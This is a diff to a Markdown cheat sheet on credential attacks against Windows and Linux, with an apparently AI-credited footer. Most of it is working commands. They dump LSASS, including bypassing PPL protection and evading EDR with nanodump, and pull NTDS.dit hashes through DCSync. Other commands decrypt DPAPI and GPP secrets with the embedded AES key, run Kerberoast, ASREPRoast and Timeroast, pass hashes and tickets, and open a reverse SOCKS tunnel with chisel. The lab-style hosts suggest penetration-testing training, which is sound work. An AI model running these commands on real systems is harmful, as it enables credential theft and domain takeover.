@@ -68,10 +68,15 @@ hashcat --force password.list -r /usr/share/hashcat/rules/best64.rule --stdout |
 | `1000` | NTLM |
 | `1800` | SHA-512 (Linux shadow) |
 | `5600` | NTLMv2 (Net-NTLMv2) |
-| `13100` | Kerberoast (TGS-REP) |
-| `18200` | ASREPRoast (AS-REP) |
+| `13100` | Kerberoast (TGS-REP, RC4 / etype 23) |
+| `19600` / `19700` | Kerberoast (TGS-REP, AES128 / AES256) |
+| `18200` | ASREPRoast (AS-REP, RC4 / etype 23) |
+| `32100` / `32200` | ASREPRoast (AS-REP, AES128 / AES256) |
+| `31300` | Timeroast (MS-SNTP) |
+| `13400` / `34300` | KeePass KDBX v2-v3 / KDBX v4 |
 | `22100` | BitLocker |
 | `3200` | bcrypt |
+| *(none)* | yescrypt `$y$`: hashcat has no mode for it, use `john --format=crypt` |
 
 ```bash
 # Basic crack
@@ -158,6 +163,16 @@ rundll32 C:\windows\system32\comsvcs.dll, MiniDump 672 C:\lsass.dmp full
 
 > [!warning] **LSASS is often PPL-protected on modern Windows** (RunAsPPL, default with Credential Guard / on Win11) — `comsvcs MiniDump` and a normal handle-open then fail with **access denied even as SYSTEM**. Options: mimikatz driver unprotect (`!+` then `!processprotect /process:lsass.exe /remove`), a handle-duplication / syscall dumper that evades the block (**nanodump** `--fork`/`--duplicate`, dumpert), or flip `RunAsPPL` in the registry and reboot (noisy). Separately, **Credential Guard** seals secrets in a VBS enclave, so even a clean dump yields **no NTLM/cleartext** for protected creds — pivot to DCSync/roasting instead. `comsvcs` is also EDR-signatured; prefer nanodump on defended hosts.
 
+### Remote — NetExec `lsassy` module
+
+```bash
+# Dump + parse LSASS over SMB in one step (local admin on the target); also saves Kerberos tickets
+nxc smb 10.129.201.126 -u Administrator -H <nthash> --local-auth -M lsassy
+nxc smb 10.129.201.126 -u Administrator -H <nthash> --local-auth -M lsassy -o METHOD=<method> SAVE_TYPE=kirbi
+```
+
+> `-M nanodump` is also shipped, for when the default dump method is blocked. Run `nxc smb -M lsassy --options` to list the methods.
+
 ### Parse Dump with Pypykatz
 
 ```bash
@@ -209,13 +224,15 @@ DPAPI protects browser credentials, Credential Manager secrets, and vault data. 
 
 ```bash
 # Linux — impacket dpapi (offline, with known user password)
-impacket-dpapi masterkey -file "/path/to/MasterKey" -password "user_password"
+impacket-dpapi masterkey -file "/path/to/MasterKey" -sid S-1-5-21-...-1103 -password "user_password"
+# ⚠ -sid is REQUIRED with -password: the user key is derived from SID+password, and without -sid
+#   the password is silently ignored. The SID is the name of the Protect\<SID>\ folder the key came from.
 
 # Get master key GUID from credential file
 impacket-dpapi credential -file "/path/to/CredFile"
 
 # Full offline chain: masterkey → decrypt credential blob
-impacket-dpapi masterkey -file "MasterKey_file" -password "Password123"
+impacket-dpapi masterkey -file "MasterKey_file" -sid <user-SID> -password "Password123"
 # Returns: decrypted master key hex
 
 impacket-dpapi credential -file "CredentialFile" -key "decrypted_master_key_hex"
@@ -250,6 +267,9 @@ vssadmin CREATE SHADOW /For=C:
 
 # Copy NTDS.dit from shadow copy
 cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\NTDS\NTDS.dit c:\NTDS\NTDS.dit
+
+# You also need the SYSTEM hive (bootkey). NTDS.dit alone can't be decrypted
+reg.exe save hklm\system c:\NTDS\SYSTEM
 ```
 
 Requires **local admin on the DC**.
@@ -257,7 +277,8 @@ Requires **local admin on the DC**.
 ### Remote (NetExec / CrackMapExec)
 
 ```bash
-nxc smb 10.129.201.57 -u Administrator -p 'Password123' --ntds     # (crackmapexec = same flag)
+nxc smb 10.129.201.57 -u Administrator -p 'Password123' --ntds        # default method = drsuapi
+nxc smb 10.129.201.57 -u Administrator -p 'Password123' --ntds vss    # shadow-copy method instead
 ```
 
 > [!note] `--ntds` doesn't copy the file — it pulls the hashes over **DRSUAPI replication (= DCSync)**, so it needs replication rights (Administrator has them), not a shell on the DC. It's the DCSync section below, wrapped in one flag.
@@ -320,7 +341,7 @@ Get-DomainUser -SPN -Properties SamAccountName,ServicePrincipalName
 Invoke-Kerberoast -OutputFormat hashcat | Select-Object -ExpandProperty hash | Out-File kerberoast.txt
 ```
 
-> [!note] AES-encrypted TGS (etype 18) is much harder to crack than RC4 (etype 23). If Rubeus returns AES hashes, request RC4 explicitly: `Rubeus.exe kerberoast /tgtdeleg /nowrap`
+> [!note] AES-encrypted TGS (etype 18) is much harder to crack than RC4 (etype 23). If Rubeus returns AES hashes, ask for RC4 with `Rubeus.exe kerberoast /tgtdeleg /nowrap` (`/usetgtdeleg` is the same flag). If the domain has RC4 disabled you'll still get AES; crack those with `-m 19700` (AES256) or `-m 19600` (AES128). Hashes start `$krb5tgs$18$` or `$krb5tgs$17$`.
 
 ### ASREPRoasting
 
@@ -349,17 +370,20 @@ Get-DomainUser -UACFilter DONT_REQUIRE_PREAUTH | Select-Object SamAccountName
 Abuses legacy **NTP** authentication: an unauthenticated client can request a signed time response for any computer account by RID, and the signature is an MD5 built from the account's password hash. Collect the response and crack it offline — **no domain credentials required**, and it works by default in modern AD. Targets **computer/trust accounts**, which ASREPRoast and Kerberoast don't reach.
 
 ```bash
-# Secura's timeroast.py — harvest hashes over UDP/123
-sudo python3 timeroast.py <dc-ip> -o timeroast_hashes.txt
-# Output is hashcat mode 31300
+# Secura's timeroast.py — harvest hashes over UDP/123 (no sudo: it uses an unprivileged source port by default)
+python3 timeroast.py <dc-ip> -o timeroast_hashes.txt
+python3 timeroast.py <dc-ip> -r 1000-3000 -o t.txt     # limit the RID range
 
-# Crack (mode 31300 = Timeroast MS-SNTP)
-hashcat -m 31300 timeroast_hashes.txt /usr/share/wordlists/rockyou.txt
+# Or NetExec
+nxc smb <dc-ip> -M timeroast
+
+# Lines look like  <RID>:$sntp-ms$<hash>$<salt>  so hashcat NEEDS --username (token-length error otherwise)
+hashcat -m 31300 --username timeroast_hashes.txt /usr/share/wordlists/rockyou.txt
 ```
 
 > [!warning] Machine account passwords are 120-char random and effectively **uncrackable** — the win is **trust accounts** and **misconfigured/predictable** computer passwords (accounts set with a known password, or where rotation is disabled). Treat it as a last-resort or a hunt for the one badly-provisioned account, not a reliable roast.
 
-> [!tip] "Targeted Timeroasting" extends this to *user* accounts on some setups by abusing the same MS-SNTP signing — worth checking current tooling if the standard computer-account sweep comes up dry.
+> [!tip] If timeroasting comes up dry, Secura's README lists three other ways to hit weak computer/trust passwords. **Computer spraying:** pre-Windows 2000 computer accounts have the lowercase hostname as their password; `nxc ldap <dc-ip> -u user -p pass -M pre2k` finds them and requests their TGTs. **Extended kerberoasting:** also roast computer and trust tickets. **Trustroasting:** get a trust ticket through a normal referral and crack it. The last two need an AD account.
 
 ---
 
@@ -393,8 +417,8 @@ Pre-2014 GPPs stored credentials encrypted with a public AES key (MS14-025). The
 
 ```bash
 # Linux — find cpassword in SYSVOL
-crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 -M gpp_password
-crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 -M gpp_autologin
+nxc smb 172.16.5.5 -u forend -p Klmcargo2 -M gpp_password
+nxc smb 172.16.5.5 -u forend -p Klmcargo2 -M gpp_autologin
 
 # Manual — mount SYSVOL or enumerate via SMB
 find /mnt/sysvol -name "*.xml" 2>/dev/null | xargs grep -l "cpassword" 2>/dev/null
@@ -406,7 +430,10 @@ gpp-decrypt 'CPASSWORD_VALUE'
 # plaintext is UTF-16LE (common mistakes: using enc[:16] as IV / decoding as UTF-8):
 python3 -c "
 import base64
-from Crypto.Cipher import AES
+try:
+    from Crypto.Cipher import AES          # pip pycryptodome
+except ImportError:
+    from Cryptodome.Cipher import AES      # Kali/Debian python3-pycryptodome
 key = b'\x4e\x99\x06\xe8\xfc\xb6\x6c\xc9\xfa\xf4\x93\x10\x62\x0f\xfe\xe8\xf4\x96\xe8\x06\xcc\x05\x79\x90\x20\x9b\x09\xa4\x33\xb6\x6c\x1b'
 b64 = 'CPASSWORD_VALUE'
 enc = base64.b64decode(b64 + '=' * ((4 - len(b64) % 4) % 4))
@@ -531,7 +558,7 @@ done
 sudo python3 mimipenguin.py
 sudo bash mimipenguin.sh
 
-sudo python2.7 laZagne.py all
+sudo python3 laZagne.py all
 python3 laZagne.py browsers
 ```
 
@@ -541,8 +568,8 @@ python3 laZagne.py browsers
 ls -l ~/.mozilla/firefox/ | grep default
 cat ~/.mozilla/firefox/1bplpd86.default-release/logins.json | jq .
 
-# Decrypt
-python3.9 firefox_decrypt.py
+# Decrypt (defaults to ~/.mozilla/firefox; pass a profile dir to target another user's)
+python3 firefox_decrypt.py
 ```
 
 ---
@@ -588,6 +615,7 @@ python3.9 firefox_decrypt.py
 | `$2y$` | bcrypt (PHP variant; Eksblowfish-based) |
 | `$5$` | SHA-256 |
 | `$6$` | SHA-512 |
+| `$y$` | yescrypt (**default** on current Debian/Ubuntu/Kali; `ENCRYPT_METHOD` in `/etc/login.defs`) |
 
 - `!` or `*` in password field = account locked (no UNIX login)
 
@@ -599,7 +627,13 @@ sudo cp /etc/shadow /tmp/shadow.bak
 unshadow /tmp/passwd.bak /tmp/shadow.bak > /tmp/unshadowed.hashes
 
 hashcat -m 1800 -a 0 /tmp/unshadowed.hashes rockyou.txt -o /tmp/cracked.txt
+
+# $y$ (yescrypt) hashes: hashcat has NO mode for them (autodetect fails). john cracks them via the system crypt(3):
+john --format=crypt --wordlist=rockyou.txt /tmp/unshadowed.hashes
+john --show /tmp/unshadowed.hashes
 ```
+
+> [!note] Check the prefix before choosing a cracker. hashcat takes the `unshadow` output directly for `$6$` lines, but drops `$y$` lines with a token-length error. yescrypt is also deliberately slow, so on CPU john it only makes sense with a small, targeted wordlist.
 
 ---
 
@@ -644,14 +678,14 @@ Invoke-SMBExec -Target 172.16.1.10 -Domain inlanefreight.htb -Username Administr
 impacket-psexec administrator@10.129.201.126 -hashes :30B3783CE2ABF1AF70F77D0660CF3453
 ```
 
-### Linux — CrackMapExec
+### Linux — NetExec
 
 ```bash
-# Spray across subnet
-crackmapexec smb 172.16.1.0/24 -u Administrator -d . -H 30B3783CE2ABF1AF70F77D0660CF3453
+# Spray a LOCAL account hash across a subnet (--local-auth replaces CME's `-d .`)
+nxc smb 172.16.1.0/24 -u Administrator --local-auth -H 30B3783CE2ABF1AF70F77D0660CF3453
 
 # Execute command
-crackmapexec smb 10.129.201.126 -u Administrator -d . -H 30B3783CE2ABF1AF70F77D0660CF3453 -x whoami
+nxc smb 10.129.201.126 -u Administrator --local-auth -H 30B3783CE2ABF1AF70F77D0660CF3453 -x whoami
 ```
 
 ### Linux — xfreerdp (RDP PtH)
@@ -662,7 +696,7 @@ reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestric
 ```
 
 ```bash
-xfreerdp /v:10.129.201.126 /u:julio /pth:64F12CDDAA88057E06A81B54E73B949B
+xfreerdp3 /v:10.129.201.126 /u:julio /pth:64F12CDDAA88057E06A81B54E73B949B   # FreeRDP 3 (plain `xfreerdp` on older installs)
 ```
 
 > UAC note: `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\LocalAccountTokenFilterPolicy` must be `1` for remote admin via PtH to work for local accounts.
@@ -764,6 +798,19 @@ export KRB5CCNAME=/tmp/krb5cc_647401106_I8I133
 klist                        # verify
 ```
 
+### Use the Ticket from Kali (impacket)
+
+Copy the ccache back to your box, or convert a Windows `.kirbi` (from Rubeus/mimikatz), then point impacket at it:
+
+```bash
+impacket-ticketConverter ticket.kirbi ticket.ccache     # kirbi ↔ ccache, either direction
+export KRB5CCNAME=$PWD/ticket.ccache
+impacket-psexec -k -no-pass inlanefreight.htb/julio@dc01.inlanefreight.htb
+impacket-secretsdump -k -no-pass inlanefreight.htb/julio@dc01.inlanefreight.htb
+```
+
+> [!note] Kerberos needs **hostnames, not IPs**. Target the FQDN, make it resolve (an `/etc/hosts` entry or the DC as DNS), and add `-dc-ip <ip>` if the KDC can't be found. Through a pivot, run these under proxychains.
+
 ### Keytab Files
 
 Keytab = Kerberos principal + encrypted key pairs for passwordless auth.
@@ -803,10 +850,10 @@ When the victim can't reach the DC directly:
 
 ```bash
 # Attacker
-sudo ./chisel server --reverse -p 8080
+./chisel server --reverse -p 9001
 
 # Victim
-./chisel client 10.10.14.33:8080 R:socks
+./chisel client 10.10.14.33:9001 R:socks      # SOCKS5 opens on the attacker at 127.0.0.1:1080
 ```
 
 Then transfer the ccache and use proxychains for AD tools.
@@ -863,7 +910,8 @@ hashcat -m 22100 backup.hash /usr/share/wordlists/rockyou.txt -o backup.cracked
 
 ```bash
 keepass2john database.kdbx > keepass.hash
-hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt
+hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt   # KDBX v2/v3 ($keepass$*2*…)
+hashcat -m 34300 keepass.hash /usr/share/wordlists/rockyou.txt   # KDBX v4 ($keepass$*4*…), the format current KeePass/KeePassXC databases usually use
 ```
 
 ---
@@ -881,21 +929,23 @@ hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt
 | DCSync (mimikatz) | `lsadump::dcsync /domain:DOM /user:krbtgt` |
 | Kerberoast | `impacket-GetUserSPNs domain.htb/user:pass -dc-ip <IP> -request -outputfile kb.txt` → `hashcat -m 13100 kb.txt rockyou.txt` |
 | ASREPRoast | `impacket-GetNPUsers domain.htb/ -no-pass -usersfile users.txt -format hashcat` → `hashcat -m 18200` |
-| Timeroast (computer/trust accts, no creds) | `python3 timeroast.py <dc-ip> -o t.txt` → `hashcat -m 31300 t.txt rockyou.txt` |
+| Timeroast (computer/trust accts, no creds) | `python3 timeroast.py <dc-ip> -o t.txt` → `hashcat -m 31300 --username t.txt rockyou.txt` |
+| Crack yescrypt `$y$` shadow hash | `john --format=crypt --wordlist=rockyou.txt unshadowed.hashes` |
+| Use a stolen ccache from Kali | `export KRB5CCNAME=t.ccache; impacket-psexec -k -no-pass dom/user@host.fqdn` |
 | GPP cpassword decrypt | `gpp-decrypt 'CPASSWORD_VALUE'` |
 | Pass the Hash (Linux) | `impacket-psexec administrator@<IP> -hashes :<NTLM_HASH>` |
 | Pass the Hash (mimikatz) | `sekurlsa::pth /domain:X /user:Y /ntlm:<hash> /run:cmd` |
 | Pass the Ticket (Rubeus) | `Rubeus.exe ptt /ticket:<file>.kirbi` |
 | OverPass the Hash → TGT | `Rubeus.exe asktgt /domain:X /user:Y /aes256:<key> /nowrap` |
-| Extract Firefox saved creds | `python3.9 firefox_decrypt.py` |
-| DPAPI masterkey decrypt | `impacket-dpapi masterkey -file MasterKey -password 'pass'` |
+| Extract Firefox saved creds | `python3 firefox_decrypt.py` |
+| DPAPI masterkey decrypt | `impacket-dpapi masterkey -file MasterKey -sid <SID> -password 'pass'` |
 | Crack password-protected file | `office2john file.docx > f.hash; john f.hash --wordlist=rockyou.txt` |
-| Crack KeePass DB | `keepass2john database.kdbx > kp.hash; hashcat -m 13400 kp.hash rockyou.txt` |
+| Crack KeePass DB | `keepass2john database.kdbx > kp.hash; hashcat -m 13400 kp.hash rockyou.txt` (KDBX4 → `-m 34300`) |
 | Extract creds from pcap | `python3 /opt/PCredz/Pcredz -f capture.pcap` |
 | Linux memory cred dump | `sudo python3 mimipenguin.py` |
 
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
+*Updated: 2026-10-12*
+*Model: claude-opus-5-5*
